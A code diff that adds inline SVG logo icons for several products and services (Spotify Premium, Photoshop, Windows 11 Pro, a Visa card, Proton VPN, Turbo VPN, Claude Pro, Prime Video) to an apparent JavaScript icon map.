+      'spotify-premium': `<svg xmlns="http://www.w3.org/2000/svg" viewBox="0 0 1333.33 1333.3"><path d="M666.66 0C298.48 0 0 298.47 0 666.65c0 368.19 298.48 666.65 666.66 666.65 368.22 0 666.67-298.45 666.67-666.65C1333.33 298.49 1034.88.03 666.65.03l.01-.04zm305.73 961.51c-11.94 19.58-37.57 25.8-57.16 13.77-156.52-95.61-353.57-117.26-585.63-64.24-22.36 5.09-44.65-8.92-49.75-31.29-5.12-22.37 8.84-44.66 31.26-49.75 253.95-58.02 471.78-33.04 647.51 74.35 19.59 12.02 25.8 37.57 13.77 57.16zm81.6-181.52c-15.05 24.45-47.05 32.17-71.49 17.13-179.2-110.15-452.35-142.05-664.31-77.7-27.49 8.3-56.52-7.19-64.86-34.63-8.28-27.49 7.22-56.46 34.66-64.82 242.11-73.46 543.1-37.88 748.89 88.58 24.44 15.05 32.16 47.05 17.12 71.46V780zm7.01-189.02c-214.87-127.62-569.36-139.35-774.5-77.09-32.94 9.99-67.78-8.6-77.76-41.55-9.98-32.96 8.6-67.77 41.56-77.78 235.49-71.49 626.96-57.68 874.34 89.18 29.69 17.59 39.41 55.85 21.81 85.44-17.52 29.63-55.89 39.4-85.42 21.8h-.03z" fill="#1ed760" fill-rule="nonzero"/></svg>`,
+
+      'photoshop-2025-26': `<svg xmlns="http://www.w3.org/2000/svg" viewBox="0 0 512 512"><path d="M90.7 6.4h330.7c50.1 0 90.7 40.5 90.7 90.7V415c0 50.1-40.5 90.7-90.7 90.7H90.7C40.5 505.6 0 465.1 0 414.9V97.1C0 46.9 40.5 6.4 90.7 6.4" fill="#001e36"/><path d="M115.2 356.5V137c0-1.5.6-2.3 2.1-2.3 3.6 0 7 0 11.9-.2 5.1-.2 10.5-.2 16.2-.4s11.9-.2 18.6-.4c6.6-.2 13-.2 19.4-.2 17.5 0 32 2.1 43.9 6.6 10.7 3.6 20.5 9.6 28.6 17.5 6.8 6.8 12.2 15.1 15.6 24.3 3.2 9 4.9 18.1 4.9 27.7 0 18.3-4.3 33.5-12.8 45.4s-20.5 20.9-34.3 26c-14.5 5.3-30.5 7.3-48 7.3-5.1 0-8.5 0-10.7-.2-2.1-.2-5.1-.2-9.2-.2v68.5c.2 1.5-.9 2.8-2.3 3h-41.4c-1.6-.1-2.5-1-2.5-2.9m46.5-180.7v71.7c3 .2 5.8.4 8.3.4h11.3c8.3 0 16.6-1.3 24.5-3.8 6.8-1.9 12.8-6 17.5-11.3 4.5-5.3 6.6-12.6 6.6-22 .2-6.6-1.5-13.2-4.9-19-3.6-5.5-8.7-9.8-14.9-12.2-7.9-3.2-16.4-4.5-25.2-4.3-5.5 0-10.5 0-14.5.2-4.2-.1-7.2.1-8.7.3m247.9 58.7c-6.4-3.4-13.2-5.8-20.5-7.3-7.9-1.7-15.8-2.8-23.9-2.8-4.3-.2-8.7.4-12.8 1.5-2.8.6-5.1 2.1-6.6 4.3-1.1 1.7-1.7 3.8-1.7 5.8 0 1.9.9 3.8 2.1 5.5 1.9 2.3 4.5 4.3 7.3 5.8 4.9 2.6 10 4.9 15.1 7 11.5 3.8 22.6 9.2 32.9 15.6 7 4.5 12.8 10.5 16.9 17.7 3.4 6.8 5.1 14.3 4.9 22 .2 10-2.8 20.1-8.3 28.4-6 8.5-14.3 15.1-23.9 19-10.5 4.5-23.3 6.8-38.6 6.8-9.8 0-19.4-.9-29-2.8-7.5-1.3-14.9-3.6-21.8-6.8-1.5-.9-2.6-2.3-2.3-4.1V313c0-.6.2-1.5.9-1.9s1.3-.2 1.9.2c8.3 4.9 17.1 8.3 26.5 10.5 8.1 2.1 16.6 3.2 25.2 3.2 8.1 0 13.9-1.1 17.7-3 3.4-1.5 5.8-5.1 5.8-9 0-3-1.7-5.8-5.1-8.5s-10.5-6-20.9-10c-10.9-3.8-20.9-9-30.3-15.4-6.6-4.7-12.2-10.9-16.2-18.1-3.4-6.8-5.1-14.3-4.9-21.8 0-9.2 2.6-17.9 7.3-25.8 5.3-8.5 13.2-15.4 22.4-19.6 10-5.1 22.6-7.5 37.8-7.5 8.7 0 17.7.6 26.5 1.9 6.4.9 12.6 2.6 18.3 4.9.9.2 1.7 1.1 2.1 1.9.2.9.4 1.7.4 2.6v34.8c0 .9-.4 1.7-1.1 2.1-2.2.4-3.2.4-4.1 0" fill="#31a8ff"/></svg>`,
+
+      'windows-11-pro': `<svg xmlns="http://www.w3.org/2000/svg" viewBox="0 0 512 94.33"><g><path fill="#0078D4" fill-rule="nonzero" d="M184.9 75.25l-11.64 0 -11.35 -43.21 -11.48 43.21 -11.9 0 -15.6 -56.16 10.56 0 11.25 44.67 12.29 -44.67 10.66 0 11.55 44.93 10.69 -44.93 10.2 0 -15.23 56.16zm327.1 -57.8l0 57.8 -9.65 0 0 -46.11c0,0 -3.31,3.06 -11.81,5.28l0 -8.23c12.63,-4.67 17.16,-8.74 17.16,-8.74l4.3 0zm-462.38 76.88l44.71 0 0 -44.71 -44.71 0 0 44.71zm-49.62 0l44.71 0 0 -44.71 -44.71 0 0 44.71zm49.62 -49.62l44.71 0 0 -44.71 -44.71 0 0 44.71zm-49.62 0l44.71 0 0 -44.71 -44.71 0 0 44.71zm483.49 -27.26l0 57.8 -9.66 0 0 -46.11c0,0 -3.31,3.06 -11.8,5.28l0 -8.23c12.62,-4.67 17.16,-8.74 17.16,-8.74l4.3 0zm-37.12 46.53c0,9.01 -8.18,12.53 -16.37,12.53 -5.33,0 -10.64,-2.06 -10.64,-2.06l0 -9.58c0,0 4.61,4.02 11.06,4.07 4.43,0 6.42,-1.4 6.42,-4.05 0.11,-2.13 -1.19,-3.3 -2.74,-4.18 -1.07,-0.64 -2.73,-1.43 -5,-2.36 -2.66,-1.15 -4.64,-2.25 -5.95,-3.32 -1.28,-1.06 -2.23,-2.32 -2.88,-3.75 -0.61,-1.44 -1.06,-3.02 -1.06,-4.94 0,-7.28 6.07,-12.42 15.77,-12.42 6.41,0 9.19,1.57 9.19,1.57l0 9.11c0,0 -4.56,-3.15 -9.29,-3.18 -3.39,0 -5.96,1.24 -6,4.03 -0.03,3.6 4.38,5.36 7.02,6.43 3.83,1.54 6.64,3.19 8.21,5.08 1.57,1.89 2.26,3.8 2.26,7.02zm-41.24 11.27l-10.41 0 -7.96 -29.29 -8.54 29.29 -10.11 0 -11.77 -40.35 9.88 0 7.69 31.35 8.98 -31.35 9.27 0 8.01 31.26 7.5 -31.26 9.06 0 -11.6 40.35zm-50.64 -20.42c0,14.02 -8.38,21.62 -20.96,21.62 -13.69,0 -20.7,-8.2 -20.7,-20.74 0,-14.35 8.4,-21.81 21.7,-21.81 12.17,0 19.96,7.78 19.96,20.93l0 0zm-9.83 0.32c0,-6.23 -2.21,-13.17 -10.65,-13.17 -8.1,0 -11.25,6.03 -11.25,13.41 0,8.02 3.78,13.13 11.19,13.13 7.93,0 10.65,-6.09 10.71,-13.37zm-48.04 20.1l0 -5.21 -0.16 0c-2.93,4.93 -8.92,6.06 -13.08,6.06 -12.4,0 -16.95,-9.63 -16.95,-19.87 0,-6.79 1.7,-12.23 5.08,-16.3 3.41,-4.1 7.96,-5.88 13.66,-5.88 8.88,0 11.29,4.94 11.29,4.94l0.16 0 0 -23.42 9.57 0 0 59.68 -9.57 0zm0.08 -23.06c0,-4.89 -3.15,-10.45 -9.78,-10.45 -7.58,0 -10.53,6.6 -10.53,14.21 0,6.64 2.78,12.67 10,12.77 7.09,0 10.25,-6.75 10.3,-12.33l0.01 -4.2zm-46.43 23.06l0 -22.54c0,-5.9 -1.83,-10.99 -7.78,-10.99 -5.92,0 -9.67,5.33 -9.67,10.72l0 22.81 -9.23 0 0 -40.48 9.23 0 0 5.73 0.16 0c3.06,-4.74 7.49,-6.41 13.27,-6.41 4.34,0 7.69,1.07 10.07,3.84 2.39,2.77 3.45,6.98 3.45,12.63l0 24.69 -9.5 0zm-35.22 -52.05c0,1.51 -0.56,2.78 -1.68,3.79 -1.09,1.01 -2.42,1.52 -3.99,1.52 -1.58,0 -2.91,-0.51 -4,-1.52 -1.09,-1.01 -1.64,-2.28 -1.64,-3.79 0,-1.55 0.55,-2.84 1.64,-3.88 1.12,-1.04 2.45,-1.56 4,-1.56 1.62,0 2.97,0.54 4.03,1.6 1.09,1.07 1.64,2.34 1.64,3.84l0 0zm-10.53 52.05l0 -40.48 9.44 0 0 40.48 -9.44 0z"/></g></svg>`,
+
+      'redotpay-visa-card': `<svg xmlns="http://www.w3.org/2000/svg" viewBox="0 0 512 305.67"><g fill-rule="nonzero"><path fill="gray" d="M48.18 0h415.64c13.26 0 25.31 5.42 34.03 14.15C506.58 22.88 512 34.92 512 48.18V257.5c0 13.25-5.42 25.3-14.15 34.03s-20.77 14.15-34.03 14.15H48.18c-13.26 0-25.3-5.42-34.03-14.15S0 270.75 0 257.5V48.18c0-13.26 5.42-25.31 14.15-34.03C22.87 5.42 34.92 0 48.18 0zm415.64 16.6H48.18c-8.68 0-16.57 3.56-22.29 9.29-5.73 5.72-9.28 13.61-9.28 22.29V257.5c0 8.67 3.55 16.56 9.28 22.29 5.72 5.72 13.62 9.28 22.29 9.28h415.64c8.67 0 16.56-3.56 22.29-9.28 5.73-5.73 9.29-13.62 9.29-22.29V48.18c0-8.67-3.56-16.57-9.29-22.29-5.72-5.73-13.62-9.29-22.29-9.29z"/><path fill="#1434CB" d="M303.27 102.24c-22.18 0-42 11.49-42 32.73 0 24.35 35.15 26.04 35.15 38.27 0 5.16-5.9 9.77-15.99 9.77-14.31 0-25-6.45-25-6.45L250.85 198s12.32 5.44 28.68 5.44c24.25 0 43.33-12.06 43.33-33.66 0-25.74-35.3-27.37-35.3-38.73 0-4.03 4.85-8.45 14.9-8.45 11.35 0 20.61 4.68 20.61 4.68l4.48-20.7s-10.08-4.34-24.28-4.34zm-202.91 1.56l-.53 3.12s9.33 1.71 17.73 5.12c10.82 3.9 11.59 6.18 13.41 13.24l19.86 76.55h26.62l41.01-98.03H191.9l-26.35 66.65-10.75-56.5c-.99-6.47-5.98-10.15-12.1-10.15H100.36zm128.78 0l-20.83 98.03h25.32l20.76-98.03h-25.25zm141.25 0c-6.11 0-9.35 3.27-11.72 8.98l-37.1 89.05h26.56l5.13-14.85h32.36l3.12 14.85h23.43l-20.44-98.03h-21.34zm3.45 26.48l7.87 36.79h-21.09l13.22-36.79z"/></g></svg>`,
+
+      'proton-vpn': `<svg viewBox="0 0 512 512" xmlns="http://www.w3.org/2000/svg" fill-rule="evenodd" clip-rule="evenodd" stroke-linejoin="round" stroke-miterlimit="2"><g transform="translate(11 11) scale(10.2083)"><clipPath id="prefix__a"><path d="M0 0h48v48H0z"/></clipPath><g clip-path="url(#prefix__a)"><path d="M14.46 32.334c1.369 2.46 4.882 2.593 6.435.244l14.484-21.901c1.536-2.323.067-5.437-2.715-5.753L4.196 1.684C1.16 1.339-1.001 4.539.476 7.193l.115.207 12.703 8.705-.154 13.847 1.32 2.382z" fill="url(#prefix___Linear2)" transform="scale(1.33333)"/><path d="M15.276 30.04l1.286-1.917 9.764-14.749c.853-1.29.038-3.02-1.506-3.197L.588 7.395l12.553 22.567a1.258 1.258 0 002.135.078z" fill="url(#prefix___Radial3)" fill-rule="nonzero" transform="scale(1.33333)"/></g></g><defs><radialGradient id="prefix___Radial3" cx="0" cy="0" r="1" gradientUnits="userSpaceOnUse" gradientTransform="matrix(-2.40732 36.6766 -47.2984 -3.1045 15.31 -2.936)"><stop offset="0" stop-color="#6d4aff"/><stop offset=".4" stop-color="#6d4aff"/><stop offset=".99" stop-color="#00f0c3"/><stop offset="1" stop-color="#00f0c3"/></radialGradient><linearGradient id="prefix___Linear2" x1="0" y1="0" x2="1" y2="0" gradientUnits="userSpaceOnUse" gradientTransform="rotate(-120.108 25.59 6.79) scale(46.1773)"><stop offset="0" stop-color="#8effee"/><stop offset=".07" stop-color="#8effee"/><stop offset=".45" stop-color="#c9c7ff"/><stop offset="1" stop-color="#7341ff"/></linearGradient></defs></svg>`,
+
+      'turbo-vpn': `<svg fill="none" version="1.1" viewBox="0 0 32 32" xmlns="http://www.w3.org/2000/svg"><g stroke-width=".94388"><path d="m22.379 1.0026c-0.03455-8.755e-4 -0.06919-0.00175-0.10383-0.00264h-6.9325c-4.5381 0.24482-6.4457 2.8813-6.9575 4.2854-1.9887 5.961-3.2262 13.682-4.1194 19.255-0.017424 0.10874-0.034716 0.21662-0.051876 0.32366l-0.29022 2.649c-0.017216 0.41823 0.021859 0.87111 0.13455 1.3109 0.55741 1.6161 2.2381 2.9776 5.9408 1.6212l3.964e-4 0.0023c3.4977-1.5254 7.6293-3.4209 11.902-5.5474 2.4325-1.4067 5.9957-4.6405 6.1784-8.7252-0.03294-3.0297-0.13441-6.206-0.34017-9.2972l-0.0012 0.00234-9.5e-5 -0.021369c-0.016922-0.25394-0.034573-0.54774-0.052884-0.85358-0.035301-0.58736-0.073245-1.2192-0.11402-1.6982-0.060408-0.33208-0.13771-0.6323-0.23314-0.90354-0.59351-1.3242-1.7562-1.9628-2.9827-2.2682-0.55934-0.096989-1.2465-0.11442-1.9767-0.13295z" clip-rule="evenodd" fill="#1ebfbf" fill-rule="evenodd"/><path d="m21.494 6.5474c0.34263 0 0.62041 0.27776 0.62041 0.6204v1.9521c0 0.35299-0.28618 0.63916-0.6392 0.63916-2.118 0-3.8349 1.717-3.8349 3.8349v2.534c0 3.9404-3.1943 7.1347-7.1347 7.1347-0.34264 0-0.6204-0.27778-0.6204-0.62041v-1.9521c0-0.35301 0.28616-0.6391 0.63916-0.6391 2.118 0 3.8349-1.717 3.8349-3.835v-2.534c0-3.9404 3.1943-7.1347 7.1347-7.1347z" fill="#fff"/><path d="m22.115 7.1679c0-0.34264-0.27778-0.6204-0.62041-0.6204-3.9404 0-7.1347 3.1943-7.1347 7.1347v2.388c0 2.118-1.717 3.835-3.8349 3.835-0.353 0-0.63916 0.28618-0.63916 0.6391v1.9521c0 0.34263 0.27777 0.62041 0.6204 0.62041 3.9403 0 7.1347-3.1943 7.1347-7.1347v-2.388c0-2.118 1.7169-3.835 3.8349-3.835 0.35301 0 0.6392-0.28617 0.6392-0.63916z"/><path d="m22.379 1.0026c-0.03455-8.755e-4 -0.06919-0.00175-0.10383-0.00264h-6.9325c-4.5381 0.24482-6.4457 2.8813-6.9575 4.2854-1.9887 5.961-3.2262 13.682-4.1194 19.255-0.017424 0.10874-0.034716 0.21662-0.051876 0.32366l-0.29022 2.649c-0.017216 0.41823 0.021859 0.87111 0.13455 1.3109 0.55741 1.6161 2.2381 2.9776 5.9408 1.6212l3.964e-4 0.0023c3.4977-1.5254 7.6293-3.4209 11.902-5.5474 2.4325-1.4067 5.9957-4.6405 6.1784-8.7252-0.03294-3.0297-0.13441-6.206-0.34017-9.2972l-0.0012 0.00234-9.5e-5 -0.021369c-0.016922-0.25394-0.034573-0.54774-0.052884-0.85358-0.035301-0.58736-0.073245-1.2192-0.11402-1.6982-0.060408-0.33208-0.13771-0.6323-0.23314-0.90354-0.59351-1.3242-1.7562-1.9628-2.9827-2.2682-0.55934-0.096989-1.2465-0.11442-1.9767-0.13295z"/></g></svg>`,
+
+      'claude-pro': `<svg xmlns="http://www.w3.org/2000/svg" viewBox="0 0 512 509.64"><path fill="#D77655" d="M115.612 0h280.775C459.974 0 512 52.026 512 115.612v278.415c0 63.587-52.026 115.612-115.613 115.612H115.612C52.026 509.639 0 457.614 0 394.027V115.612C0 52.026 52.026 0 115.612 0z"/><path fill="#FCF2EE" fill-rule="nonzero" d="M142.27 316.619l73.655-41.326 1.238-3.589-1.238-1.996-3.589-.001-12.31-.759-42.084-1.138-36.498-1.516-35.361-1.896-8.897-1.895-8.34-10.995.859-5.484 7.482-5.03 10.717.935 23.683 1.617 35.537 2.452 25.782 1.517 38.193 3.968h6.064l.86-2.451-2.073-1.517-1.618-1.517-36.776-24.922-39.81-26.338-20.852-15.166-11.273-7.683-5.687-7.204-2.451-15.721 10.237-11.273 13.75.935 3.513.936 13.928 10.716 29.749 23.027 38.848 28.612 5.687 4.727 2.275-1.617.278-1.138-2.553-4.271-21.13-38.193-22.546-38.848-10.035-16.101-2.654-9.655c-.935-3.968-1.617-7.304-1.617-11.374l11.652-15.823 6.445-2.073 15.545 2.073 6.547 5.687 9.655 22.092 15.646 34.78 24.265 47.291 7.103 14.028 3.791 12.992 1.416 3.968 2.449-.001v-2.275l1.997-26.641 3.69-32.707 3.589-42.084 1.239-11.854 5.863-14.206 11.652-7.683 9.099 4.348 7.482 10.716-1.036 6.926-4.449 28.915-8.72 45.294-5.687 30.331h3.313l3.792-3.791 15.342-20.372 25.782-32.227 11.374-12.789 13.27-14.129 8.517-6.724 16.1-.001 11.854 17.617-5.307 18.199-16.581 21.029-13.75 17.819-19.716 26.54-12.309 21.231 1.138 1.694 2.932-.278 44.536-9.479 24.062-4.347 28.714-4.928 12.992 6.066 1.416 6.167-5.106 12.613-30.71 7.583-36.018 7.204-53.636 12.689-.657.48.758.935 24.164 2.275 10.337.556h25.301l47.114 3.514 12.309 8.139 7.381 9.959-1.238 7.583-18.957 9.655-25.579-6.066-59.702-14.205-20.474-5.106-2.83-.001v1.694l17.061 16.682 31.266 28.233 39.152 36.397 1.997 8.999-5.03 7.102-5.307-.758-34.401-25.883-13.27-11.651-30.053-25.302-1.996-.001v2.654l6.926 10.136 36.574 54.975 1.895 16.859-2.653 5.485-9.479 3.311-10.414-1.895-21.408-30.054-22.092-33.844-17.819-30.331-2.173 1.238-10.515 113.261-4.929 5.788-11.374 4.348-9.478-7.204-5.03-11.652 5.03-23.027 6.066-30.052 4.928-23.886 4.449-29.674 2.654-9.858-.177-.657-2.173.278-22.37 30.71-34.021 45.977-26.919 28.815-6.445 2.553-11.173-5.789 1.037-10.337 6.243-9.2 37.257-47.392 22.47-29.371 14.508-16.961-.101-2.451h-.859l-98.954 64.251-17.618 2.275-7.583-7.103.936-11.652 3.589-3.791 29.749-20.474-.101.102.024.101z"/></svg>`,
+
+      'prime-video': `<svg xmlns="http://www.w3.org/2000/svg" viewBox="0 0 800.3 246.3"><path d="M396.5 246.3v-.4c.4-.5 1.1-.8 1.7-.7 2.9-.1 5.7-.1 8.6 0 .6 0 1.3.2 1.7.7v.4z" fill="#d1effa"/><path d="M408.5 245.9q-6-.15-12 0c-5.5-.3-11-.5-16.5-.9-14.6-1.1-29.1-3.3-43.3-6.6-49.1-11.4-92.2-34.3-129.8-67.6-3.5-3.1-6.8-6.3-10.2-9.5-.8-.7-1.5-1.7-1.9-2.7-.6-1.4-.3-2.9.7-4s2.6-1.5 4-.9c.9.4 1.8.8 2.6 1.3 35.9 22.2 75.1 38.4 116.2 48q20.7 4.8 41.7 7.5c20.1 2.5 40.4 3.4 60.6 2.7 10.9-.3 21.7-1.3 32.5-2.7 25.2-3.2 50.1-8.9 74.2-16.9 12.7-4.2 25.1-9 37.2-14.6 1.8-1 4-1.3 6-.8 3.3.8 5.3 4.2 4.5 7.5-.1.4-.3.9-.5 1.3-.8 1.5-1.9 2.8-3.3 3.8-11.5 9-23.9 16.9-37 23.5-24.7 12.5-51.1 21.4-78.3 26.5q-23.55 4.2-47.4 5.1M260.4 43.2c2.5-1.5 5.1-3.1 7.8-4.5 7-3.6 14.8-5.4 22.7-5 5.7.3 10.9 1.9 14.9 6.1 3.8 3.9 5.2 8.7 5.6 13.9.1 1.1.1 2.2.1 3.4v51.8c0 4.5-.6 5.1-5.1 5.1h-12.2c-.8 0-1.6 0-2.4-.1-1.2-.1-2.2-1.1-2.4-2.3-.2-1.1-.2-2.2-.2-3.3V62c.1-1.9-.1-3.7-.6-5.5-.8-3.1-3.6-5.3-6.8-5.5-5.9-.4-11.8.8-17.2 3.3-.8.2-1.3 1-1.2 1.8v52.6c0 1 0 1.9-.2 2.9 0 1.4-1.1 2.4-2.5 2.4-1.5.1-3 .1-4.6.1h-10.6c-3.7 0-4.5-.9-4.5-4.6V62.2c0-1.7-.1-3.5-.5-5.2-.7-3.4-3.6-5.8-7-6-6-.4-12.1.8-17.5 3.4-.8.2-1.3 1.1-1.1 1.9v53.3c0 3.7-.8 4.5-4.5 4.5H197c-3.5 0-4.4-1-4.4-4.4V40.3q0-1.2.3-2.4c.4-1.2 1.6-1.9 2.8-1.9h12.5c1.8 0 2.9 1.1 3.5 2.8.5 1.4.8 2.7 1.3 4.2 1 0 1.6-.7 2.3-1.1 5.5-3.4 11.3-6.3 17.8-7.5q7.5-1.5 15 0c4.7 1 8.9 3.8 11.6 7.8.2.3.4.5.6.7-.1.1 0 .1.1.3" fill="#00a8e1"/><path d="M467.7 93c.6-2 1.2-3.9 1.8-5.9 4.6-15.5 9.2-30.9 13.8-46.4l.6-1.8c.5-1.8 2.2-2.9 4-2.9h15.2c3.8 0 4.6 1.1 3.3 4.7l-6 15.9c-6.7 17.4-13.4 34.9-20.1 52.3-.2.6-.5 1.2-.7 1.8-.7 2.1-2.8 3.5-5 3.3q-6.6-.15-13.2 0c-3.1.1-4.9-1.3-6-4.1-2.5-6.6-5.1-13.3-7.6-19.9-6-15.7-12.1-31.4-18.1-47.2-.6-1.2-1-2.6-1.3-3.9-.3-2 .4-3 2.4-3 5.7-.1 11.4 0 17 0 2.4 0 3.5 1.6 4.1 3.7 1.1 3.8 2.2 7.7 3.4 11.5 4.1 13.9 8.1 27.9 12.2 41.8-.1.1 0 .1.2.1" fill="#e0e0e0"/><path d="M112.6 47c.7-.2 1.3-.6 1.7-1.2q2.7-2.7 5.7-5.1c5.2-4 11.7-6 18.2-5.5 2.6.1 3.5.9 3.7 3.4.2 3.4.1 6.9.1 10.3.1 1.4 0 2.7-.2 4.1-.4 1.8-1.1 2.5-2.9 2.7-1.4.1-2.7 0-4.1-.1-6.7-.6-13.2.7-19.5 2.8-1.4.5-1.4 1.5-1.4 2.6v48c0 .9 0 1.7-.1 2.6-.1 1.3-1.1 2.3-2.4 2.3-.7.1-1.5.1-2.2.1h-13c-.7 0-1.5 0-2.2-.1-1.3-.1-2.3-1.2-2.4-2.5-.1-.8-.1-1.6-.1-2.4V41c0-4.6.5-5.1 5.1-5.1h9.6c2.6 0 3.8.9 4.5 3.4s1.3 5 1.9 7.7m467.8 101.4c6.6.2 13.1.6 19.5 2.3 1.8.5 3.5 1.1 5.2 1.9 2.3.9 3.8 3.1 4.1 5.5.4 2.8.5 5.7.3 8.6-1.3 17.1-6.6 33.6-15.4 48.3-3.2 5.3-7.1 10.1-11.6 14.3-.9.9-2 1.6-3.2 2-1.9.5-3.1-.5-3.2-2.4.1-1 .3-2 .7-3 3.5-9.4 6.9-18.7 9.6-28.4 1.6-5.3 2.7-10.7 3.4-16.2.2-2 .3-4 .1-6-.1-3.4-2.3-6.3-5.6-7.3q-4.65-1.5-9.6-1.8c-9.2-.4-18.4 0-27.5 1.2l-12.1 1.5c-1.3.1-2.5 0-3.2-1.2s-.4-2.4.3-3.6c.8-1.1 1.8-2.1 3-2.8 7.4-5.3 15.7-8.5 24.5-10.6 6.8-1.4 13.7-2.1 20.7-2.3" fill="#00a8e1"/><path d="M538.5 75v36c-.2 2-1.1 2.9-3.1 3-5.4.1-10.7.1-16.1 0-2 0-2.9-1-3.1-2.9-.1-.6-.1-1.3-.1-1.9V40c.1-3.1.9-4 4-4h14.4c3.1 0 4 .9 4 4z" fill="#e0e0e0"/><path d="M151.6 74.8V39.3c.1-2.4 1-3.3 3.4-3.4q7.8-.15 15.6 0c2.3 0 3 .7 3.2 3 .1.9.1 1.7.1 2.6v66.6c0 1.1-.1 2.2-.2 3.3-.1 1.3-1.1 2.2-2.4 2.3-.6.1-1.1.1-1.7.1h-13.9c-.5 0-.9 0-1.4-.1-1.4-.1-2.6-1.2-2.7-2.6-.1-.8-.1-1.6-.1-2.4.1-11.1.1-22.5.1-33.9M163.2.1c1.6-.1 3.2.2 4.7.7 5.4 1.8 8.2 6.5 7.7 12.6-.4 5.2-4.3 9.4-9.5 10.2-2.2.4-4.5.4-6.7 0-5.7-1.1-9.9-5.3-9.5-12.5.6-7.1 5.3-11 13.3-11" fill="#00a8e1"/><path d="M527.4.1c2-.2 4 .2 5.9 1 3.9 1.5 6.6 5.1 6.8 9.3.8 9.1-5.3 13.7-13.4 13.5-1.1 0-2.2-.2-3.3-.4-6.2-1.5-9.4-6.3-8.8-13.2.5-5.5 4.8-9.6 10.7-10.1.7-.1 1.4-.2 2.1-.1" fill="#e0e0e0"/><path d="M76.7 66.6c-.4-5.2-1.8-10.3-3.9-15-4.1-8.6-10.4-14.9-20-17.1-11-2.4-20.9 0-29.9 6.7q-.9.9-2.1 1.5c-.2-.1-.4-.2-.4-.3-.3-1-.5-2-.8-3-.8-2.5-1.8-3.4-4.5-3.4-3 0-6.1.1-9.1 0-2.3-.1-4.4.2-6 2 0 35 0 70.1.1 105 1.3 2.1 3.3 2.5 5.6 2.4 3.6-.1 7.2 0 10.8 0 6.3 0 6.3 0 6.3-6.2v-28.5c0-.7-.3-1.5.4-2.1 5 3.9 11.1 6.3 17.4 6.9 8.8.9 16.8-1.3 23.5-7.3 4.9-4.5 8.5-10.3 10.4-16.7 2.7-8.2 2.9-16.5 2.2-24.9M52.8 87.3c-.7 3.1-2.3 5.9-4.6 8-2.6 2.2-5.8 3.5-9.2 3.5-5.1.3-10.1-.8-14.6-3.2-1.1-.5-1.8-1.6-1.7-2.8V74.7c0-6 .1-12 0-18-.1-1.4.7-2.6 2-3.1 5.5-2.6 11.2-3.8 17.2-2.6 4.2.6 7.8 3.3 9.5 7.2 1.5 3.2 2.4 6.7 2.6 10.2.6 6.4.6 12.8-1.2 18.9" fill="#00a8e1"/><path d="M624.9.8H611c-3.8 0-4.5.7-4.5 4.5v32.4c0 .7.3 1.4-.2 2.1-.9-.1-1.4-.7-2.1-1.1-10.4-6.1-21.3-7.2-32.3-2.1-7.7 3.6-12.5 10.1-15.6 17.8-3 7.4-3.7 15.2-3.5 23.1 0 7.4 1.7 14.7 5 21.3 3.8 7.3 9.3 12.9 17.3 15.3 10.9 3.4 21.1 1.7 30.4-5.2.7-.4 1.1-1.1 2-1.3.5 1.1.9 2.3 1.1 3.5.4 1.6 1.8 2.7 3.5 2.7h2.4c3.6 0 7.1.1 10.6 0 2.8 0 3.6-.9 3.7-3.8V4.6c-.1-3.1-.9-3.8-3.9-3.8m-18.3 73.6v18.2c.2 1.2-.5 2.3-1.6 2.8-4.8 2.7-10.3 3.8-15.7 3-4.6-.5-8.6-3.3-10.7-7.4-1.6-3.2-2.5-6.6-2.8-10.1-.8-6.3-.3-12.7 1.2-18.8.5-1.7 1.1-3.3 2-4.9 2.1-3.9 6.1-6.4 10.5-6.7 5.3-.5 10.6.5 15.4 2.7 1.2.4 1.9 1.6 1.8 2.9-.2 6.2-.1 12.2-.1 18.3" fill="#e0e0e0"/><path d="M348 81.3c7.5 1.4 15.2 1.5 22.7.3 4.4-.6 8.6-1.9 12.5-4 4.5-2.6 7.8-6.2 9.2-11.2 3.5-12.6-1.9-25.3-15-30-6.4-2.1-13.2-2.8-19.9-1.9-15.8 1.8-26.1 10.5-30.8 25.6-3.3 10.3-2.9 20.8-.2 31.2 3.5 13.3 12.3 21.2 25.6 24 7.6 1.7 15.3 1.4 22.9.2 4-.7 8-1.7 11.8-3.2 2.3-.9 3.5-2.3 3.4-4.9-.1-2.4 0-4.9 0-7.4 0-3-1.2-3.9-4.1-3.2s-5.7 1.3-8.6 1.9c-6.2 1.3-12.6 1.3-18.8.2-8.5-1.7-14-9-13.5-18 .9.1 1.9.2 2.8.4M345.5 66c.3-2.4 1-4.7 1.9-6.9 3-7.3 9.3-9.8 15.7-9.4 1.8.1 3.6.5 5.3 1.2 2.6 1.1 4.3 3.5 4.6 6.3.3 1.7.2 3.5-.3 5.2-1.2 3.6-4.1 5.1-7.6 5.8-2.1.5-4.3.7-6.5.5-3.9 0-7.9-.3-11.8-.9-1.5-.2-1.5-.2-1.3-1.8" fill="#00a8e1"/><path d="M685.3 82.3c5.8-.4 11.6-1.5 16.8-4.3 5.3-2.6 9-7.5 10.1-13.3.7-3.6.7-7.4-.1-11-2.1-9-7.8-14.6-16.4-17.5-4.8-1.5-9.9-2.1-14.9-1.9-16.8.4-29.6 8.9-34.8 25.7-3.5 11.1-3 22.4.4 33.5 3.5 11.4 11.5 18.3 22.9 21.4 4.9 1.2 10 1.7 15 1.5 7.3-.1 14.6-1.5 21.5-4.1 2.9-1.1 3.6-2.1 3.6-5.2v-7.2c-.1-2.9-1.3-3.9-4.2-3.2-2.2.6-4.3 1.1-6.5 1.6-6.7 1.6-13.7 1.9-20.5.7-6.8-1.3-11.4-5.2-13.2-12-.5-2-.9-4-1.1-6.1.5 0 1 0 1.4.2 6.6 1.2 13.3 1.7 20 1.2m-20.9-16c.7-3.9 1.6-7.7 4-10.9 3.7-4.9 8.8-6.3 14.6-5.7.5 0 .9.2 1.4.2 7 1.1 8.7 6.7 7.4 12.1-1 4-4.3 5.5-8 6.2-2 .4-4.1.6-6.2.5-4.1-.1-8.1-.4-12.1-1-.9-.1-1.3-.5-1.1-1.4" fill="#e0e0e0"/></svg>`,
+
